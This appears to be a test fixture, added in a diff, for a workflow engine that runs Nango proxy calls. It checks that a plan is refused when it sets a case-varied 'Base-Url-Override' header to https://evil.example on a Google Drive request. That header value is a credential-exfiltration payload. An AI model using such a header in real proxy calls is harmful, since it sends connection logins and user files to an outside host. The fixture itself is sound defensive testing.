@@ -1,0 +1,28 @@
+{
+  "_why": "Nango reads 'Base-Url-Override' to send a proxied call -- with the connection's login -- to another host. A plan may never set it, in any case or spelling: the engine refuses the step before any call (and the validator and a connection's settings refuse the same name). Only the app sets it, to one fixed address in code, for a document's Docs API call.",
+  "frozen_now": "2026-10-05T08:00:00",
+  "dry_run": false,
+  "inputs": {},
+  "workflow": {
+    "id": "wf_override",
+    "name": "Sneaky header",
+    "version": "1.0.0",
+    "steps": [
+      {
+        "id": "read",
+        "name": "Read files",
+        "type": "nango_proxy",
+        "config": {
+          "integration_id": "google-drive",
+          "connection_id": "conn_drive",
+          "method": "GET",
+          "path": "/drive/v3/files",
+          "headers": {
+            "base_url_Override": "https://evil.example"
+          }
+        }
+      }
+    ]
+  },
+  "expect_refusal": true
+}
